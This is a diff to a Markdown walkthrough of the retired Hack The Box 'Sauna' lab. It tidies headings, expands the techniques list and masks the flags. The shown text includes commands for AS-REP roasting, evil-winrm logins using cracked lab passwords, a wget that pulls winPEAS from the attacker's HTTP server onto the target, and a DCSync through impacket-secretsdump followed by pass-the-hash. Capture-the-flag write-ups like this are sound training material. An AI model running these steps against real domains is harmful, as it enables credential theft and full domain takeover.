@@ -1,4 +1,4 @@
-# SAUNA
+# Sauna
 
 [Machine link](https://app.hackthebox.com/machines/Sauna)
 
@@ -6,21 +6,21 @@
 ![OS](https://img.shields.io/badge/OS-Windows-blue)
 ![Difficulty](https://img.shields.io/badge/Difficulty-Easy-yellow)
 
-| Property         | Value                                     |
-| ---------------- | ----------------------------------------- |
-| **OS**           | Windows                                   |
-| **Difficulty**   | Easy                                      |
-| **Release Date** | 2020-02-15                                |
-| **Retire Date**  | 2020-07-18                                |
-| **IP**           | `10.129.95.180`                           |
-| **Techniques**   | `hashcat`, `passthehash`                  |
-| **Tags**         | `#windows`, `#activedirectory` `#winpeas` |
+| Property         | Value                                                                                                                                      |
+| ---------------- | ------------------------------------------------------------------------------------------------------------------------------------------ |
+| **OS**           | Windows                                                                                                                                    |
+| **Difficulty**   | Easy                                                                                                                                       |
+| **Release Date** | 2020-02-15                                                                                                                                 |
+| **Retire Date**  | 2020-07-18                                                                                                                                 |
+| **IP**           | `10.129.95.180`                                                                                                                            |
+| **Techniques**   | Username enumeration (`kerbrute`), AS-REP Roasting (`GetNPUsers.py` / `hashcat`), WinRM (`evil-winrm`), AutoLogon registry creds (`winPEAS`), BloodHound (`SharpHound`), DCSync (`impacket-secretsdump`), Pass-the-Hash (`impacket-psexec`) |
+| **Tags**         | `#windows` `#activedirectory` `#asreproast` `#dcsync` `#pth` `#winpeas`                                                                    |
 
 ---
 
 ## Summary
 
-Sauna is an easy difficulty Windows machine that features Active Directory enumeration and exploitation. Possible usernames can be derived from employee full names listed on the website. With these usernames, an ASREPRoasting attack can be performed, which results in hash for an account that doesn&amp;#039;t require Kerberos pre-authentication. This hash can be subjected to an offline brute force attack, in order to recover the plaintext password for a user that is able to WinRM to the box. Running WinPEAS reveals that another system user has been configured to automatically login and it identifies their password. This second user also has Windows remote management permissions. BloodHound reveals that this user has the DS-Replication-Get-Changes-All extended right, which allows them to dump password hashes from the Domain Controller in a DCSync attack. Executing this attack returns the hash of the primary domain administrator, which can be used with Impacket&amp;#039;s psexec.py in order to gain a shell on the box as `NT_AUTHORITY\SYSTEM`.
+**Sauna** is an easy Windows machine featuring Active Directory enumeration and exploitation. Candidate usernames are derived from employee full names listed on the bank website, enabling an **AS-REP Roasting** attack against an account (`fsmith`) that doesn't require Kerberos pre-authentication. Cracking the returned hash offline recovers `fsmith`'s password, granting WinRM access. Running `winPEAS` uncovers plaintext `AutoLogon` registry credentials for `svc_loanmanager`, and `BloodHound` reveals that this account holds the `DS-Replication-Get-Changes-All` extended right—allowing a **DCSync** attack to dump the Domain Administrator's NTLM hash and obtain a `NT AUTHORITY\SYSTEM` shell via Impacket's `psexec.py`.
 
 ---
 
@@ -57,13 +57,13 @@ PORT     STATE SERVICE       VERSION
 Service Info: Host: SAUNA; OS: Windows; CPE: cpe:/o:microsoft:windows
 ```
 
-## Task 1
+### Task 1
 
 **What is the name of the HTML file that reveals the names of users working at the target company?**
 
 **ans:** `about.html`
 
-## Task 2
+### Task 2
 
 **Which user has Kerberos Pre-Authentication disabled?**
 
@@ -114,7 +114,7 @@ Version: v1.0.3 (9dad6e1) - 12/28/26 - Ronnie Flathers @ropnop
 
 **ans:** `fsmith`
 
-## Task 3
+### Task 3
 
 **What is the hash format returned from this AS-REP Roasting attack? Given the answer as the string between the first and third $ characters, including the $.**
 
@@ -134,7 +134,7 @@ f56968606f30559f61cef4464badadc0baace44c3a93d6084ea31c83e438c91fb5b58ed96138cab7
 
 **ans:** `$krb5asrep$23$`
 
-## Task 4
+### Task 4
 
 **What is the password of the user fsmith?**
 
@@ -187,17 +187,17 @@ f56968606f30559f61cef4464badadc0baace44c3a93d6084ea31c83e438c91fb5b58ed96138cab7
 
 **ans:** `Thestrokes23`
 
-## Task 5
+### Task 5
 
 **Now that you have a valid set of credentials, on what port can you connect to the machine and get an interactive shell?**
 
-WinRM's port
+WinRM's port:
 
 **ans:** `5985`
 
-## User Flag
+### Task 6: User Flag
 
-ssh into the victim server with fsmith's credentials
+Connect via WinRM with `fsmith`'s credentials:
 
 ```console
 evil-winrm -i EGOTISTICAL-BANK.LOCAL -u fsmith -p Thestrokes23
@@ -240,15 +240,14 @@ Mode                LastWriteTime         Length Name
 
 
 *Evil-WinRM* PS C:\Users\FSmith\Desktop> type "C:/Users/FSmith/Desktop/user.txt"
-aca67dc9146aa5c390998a8f5b21f418
+aca6…f418
 ```
 
-## Task 7
+### Task 7
 
 **What user is configured to autologin?**
 
-Download winPEAS and upload to the victim server then run it `https://github.com/peass-ng/PEASS-ng/releases/download/20261228-09a5ca5e/winPEASx64.exe`
-I setup a python server on my local machine, then download the file on the victim server
+Download `winPEAS` (`https://github.com/peass-ng/PEASS-ng/releases/download/20261228-09a5ca5e/winPEASx64.exe`), upload it to the target, and run it. I set up a Python HTTP server on my local machine, then download the file on the target:
 
 ```console
 *Evil-WinRM* PS C:\Users\FSmith\Desktop> wget http://10.10.15.70:8000/winPEASx64.exe -outfile winpeas.exe
@@ -302,13 +301,13 @@ ___________ Looking for AutoLogon credentials (T1552.002)
 
 **ans:** `svc_loanmanager`
 
-## Task 8
+### Task 8
 
 **What is the password of the svc_loanmanager user?**
 
 **ans:** `Moneymakestheworldgoround!`
 
-## Task 9
+### Task 9
 
 **What is the dangerous permission does Bloodhound show the svc_loanmanager user has over the domain? If there is more than one permission, give the longest.**
 
@@ -389,13 +388,15 @@ bloodhound-start
 
 **ans:** `GetChangesAll`
 
-## Task 10
+### Task 10
 
 **You know that the user svc_loanmanager is able to perform a DCSync attack. By doing so, you will get the hash for the Administrator user. What is the common name of the attack that allows users to authenticate with their hashes instead of cleartext passwords?**
 
 **ans:** `Pass the Hash`
 
-## Root Flag
+### Root Flag
+
+Perform a DCSync attack with `impacket-secretsdump` as `svc_loanmgr`, then Pass-the-Hash with `impacket-psexec` to obtain a `SYSTEM` shell:
 
 ```console
 _ impacket-secretsdump 'svc_loanmgr:Moneymakestheworldgoround!@10.129.95.180'
@@ -482,5 +483,5 @@ C:\Users\Administrator\Desktop> dir
                2 Dir(s)   7,804,129,280 bytes free
 
 C:\Users\Administrator\Desktop> type root.txt
-f4bfc4e37da96f11a1dc77f385b433f8
+f4bf…33f8
 ```
